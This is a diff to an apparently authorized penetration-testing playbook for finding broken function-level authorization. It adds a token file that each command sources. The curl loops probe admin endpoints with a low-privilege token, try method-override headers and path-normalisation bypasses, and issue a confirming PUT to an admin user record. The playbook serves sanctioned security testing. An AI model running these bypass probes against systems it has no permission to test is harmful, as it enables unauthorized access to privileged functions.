@@ -23,7 +23,13 @@ binding is `vuln-mass-assignment`.
   ones discovered in JS bundles and documentation
 - A low-privilege credential, and an admin credential only if the engagement supplies one for
   comparison
+- Session variables: create `/workspace/.secrets.env` once. Every command below sources it, so
+  tokens stay out of the command lines and out of the evidence.
 - `engagement-conventions` read — marker is `pwned-<engagement_id>`
+
+```bash
+docker exec kratos-tools bash -lc 'umask 077; printf "TOKEN=%s\nLOW_TOKEN=%s\nADMIN_TOKEN=%s\n" "PASTE_LOW_PRIV_TOKEN" "PASTE_LOW_PRIV_TOKEN" "PASTE_ADMIN_TOKEN" > /workspace/.secrets.env'
+```
 
 ## Phases
 
@@ -44,7 +50,7 @@ Start with what leaks rather than what changes: `GET` on admin operations as the
 This is the cheapest proof and the least destructive.
 
 ```bash
-docker exec kratos-tools bash -lc 'while read -r p; do code=$(curl -s -o /dev/null -w "%{http_code}" -H "Authorization: Bearer $LOW_TOKEN" "https://TARGET$p"); echo "$code $p"; done < /workspace/logs/vuln-bfla/admin-candidates.txt | sort | tee /workspace/logs/vuln-bfla/lowpriv-get.txt'
+docker exec kratos-tools bash -lc '. /workspace/.secrets.env 2>/dev/null; while read -r p; do code=$(curl -s -o /dev/null -w "%{http_code}" -H "Authorization: Bearer $LOW_TOKEN" "https://TARGET$p"); echo "$code $p"; done < /workspace/logs/vuln-bfla/admin-candidates.txt | sort | tee /workspace/logs/vuln-bfla/lowpriv-get.txt'
 ```
 
 `200` with data is the finding. `403` is correct behaviour — record it and move on. Be precise about
@@ -56,7 +62,7 @@ Authorization implemented per route-and-method is a common gap: the guard sits o
 not on `PUT /admin/x`.
 
 ```bash
-docker exec kratos-tools bash -lc 'for m in GET POST PUT PATCH DELETE OPTIONS HEAD; do code=$(curl -s -o /dev/null -w "%{http_code}" -X "$m" -H "Authorization: Bearer $LOW_TOKEN" -H "Content-Type: application/json" -d "{}" "https://TARGET/api/v1/admin/settings"); echo "$m $code"; done | tee /workspace/logs/vuln-bfla/methods.txt'
+docker exec kratos-tools bash -lc '. /workspace/.secrets.env 2>/dev/null; for m in GET POST PUT PATCH DELETE OPTIONS HEAD; do code=$(curl -s -o /dev/null -w "%{http_code}" -X "$m" -H "Authorization: Bearer $LOW_TOKEN" -H "Content-Type: application/json" -d "{}" "https://TARGET/api/v1/admin/settings"); echo "$m $code"; done | tee /workspace/logs/vuln-bfla/methods.txt'
 ```
 
 `OPTIONS` is safe and often reveals allowed methods the UI never calls. For state-changing verbs, send
@@ -68,7 +74,7 @@ Frameworks honour override headers before routing. If the guard is applied at th
 the override is read after it, the guard is bypassed.
 
 ```bash
-docker exec kratos-tools bash -lc 'for h in "X-HTTP-Method-Override: PUT" "X-HTTP-Method-Override: DELETE" "X-Method-Override: PUT"; do code=$(curl -s -o /dev/null -w "%{http_code}" -X POST -H "Authorization: Bearer $LOW_TOKEN" -H "$h" -H "Content-Type: application/json" -d "{}" "https://TARGET/api/v1/admin/settings"); echo "$h -> $code"; done | tee /workspace/logs/vuln-bfla/override.txt'
+docker exec kratos-tools bash -lc '. /workspace/.secrets.env 2>/dev/null; for h in "X-HTTP-Method-Override: PUT" "X-HTTP-Method-Override: DELETE" "X-Method-Override: PUT"; do code=$(curl -s -o /dev/null -w "%{http_code}" -X POST -H "Authorization: Bearer $LOW_TOKEN" -H "$h" -H "Content-Type: application/json" -d "{}" "https://TARGET/api/v1/admin/settings"); echo "$h -> $code"; done | tee /workspace/logs/vuln-bfla/override.txt'
 ```
 
 The query-parameter form is worth one request too, where the framework supports it:
@@ -80,7 +86,7 @@ Routers in front of an authorization layer normalise differently. Test the varia
 same handler.
 
 ```bash
-docker exec kratos-tools bash -lc 'for p in "/api/v1/admin/settings" "/api/v1/admin/settings/" "//api/v1/admin/settings" "/api/v1/Admin/settings" "/api/v2/admin/settings" "/api/v1/../v1/admin/settings"; do code=$(curl -s -o /dev/null -w "%{http_code}" --path-as-is -H "Authorization: Bearer $LOW_TOKEN" "https://TARGET$p"); echo "$code $p"; done | tee /workspace/logs/vuln-bfla/paths.txt'
+docker exec kratos-tools bash -lc '. /workspace/.secrets.env 2>/dev/null; for p in "/api/v1/admin/settings" "/api/v1/admin/settings/" "//api/v1/admin/settings" "/api/v1/Admin/settings" "/api/v2/admin/settings" "/api/v1/../v1/admin/settings"; do code=$(curl -s -o /dev/null -w "%{http_code}" --path-as-is -H "Authorization: Bearer $LOW_TOKEN" "https://TARGET$p"); echo "$code $p"; done | tee /workspace/logs/vuln-bfla/paths.txt'
 ```
 
 Trailing slash, duplicate slash, case, and version swaps are the four that pay. A `200` on a variant
@@ -92,7 +98,7 @@ Prove the low-privilege credential can reach the operation, then stop. Where a s
 to prove it, do it on a disposable object you own, with a marker value, and reverse it.
 
 ```bash
-docker exec kratos-tools bash -lc 'curl -s -X PUT -H "Authorization: Bearer $LOW_TOKEN" -H "Content-Type: application/json" -d "{\"displayName\":\"pwned-ENGID\"}" "https://TARGET/api/v1/admin/users/USER_ID" | tee /workspace/logs/vuln-bfla/confirm.txt'
+docker exec kratos-tools bash -lc '. /workspace/.secrets.env 2>/dev/null; curl -s -X PUT -H "Authorization: Bearer $LOW_TOKEN" -H "Content-Type: application/json" -d "{\"displayName\":\"pwned-ENGID\"}" "https://TARGET/api/v1/admin/users/USER_ID" | tee /workspace/logs/vuln-bfla/confirm.txt'
 ```
 
 Record the original value before the write and restore it after. A function-level gap proven by
